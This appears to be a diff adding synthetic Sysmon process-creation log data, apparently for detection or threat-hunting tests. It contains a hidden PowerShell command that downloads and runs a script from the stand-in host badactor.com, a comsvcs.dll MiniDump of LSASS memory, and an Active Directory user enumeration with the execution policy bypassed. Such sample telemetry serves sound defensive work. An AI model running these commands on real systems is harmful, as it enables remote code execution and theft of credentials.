@@ -1,0 +1,5 @@
+timestamp,log_source,event_id,host,account_key,process_id,image,command_line
+2026-11-09T03:12:00Z,Sysmon:ProcessCreate,1,HR-DESKTOP-12,ebarb,9104,cmd.exe,"cmd.exe /c powershell.exe -nop -w hidden -c ""IEX(New-Object Net.WebClient).DownloadString('http://badactor.com/payload.ps1')"""
+2026-11-09T03:12:05Z,Sysmon:ProcessCreate,1,HR-DESKTOP-12,SYSTEM,9188,rundll32.exe,"rundll32.exe C:\windows\system32\comsvcs.dll, MiniDump 624 C:\windows\temp\lsass.dmp full"
+2026-11-09T08:16:01Z,Sysmon:ProcessCreate,1,FIN-LAPTOP-01,ebarb,3120,excel.exe,"excel.exe /o ""C:\Users\ebarb\Documents\Q3_Report.xlsx"""
+2026-11-09T19:13:00Z,Sysmon:ProcessCreate,1,DC-01,rree,4412,powershell.exe,"powershell.exe -ExecutionPolicy Bypass -Command ""Get-ADUser -Filter *"""
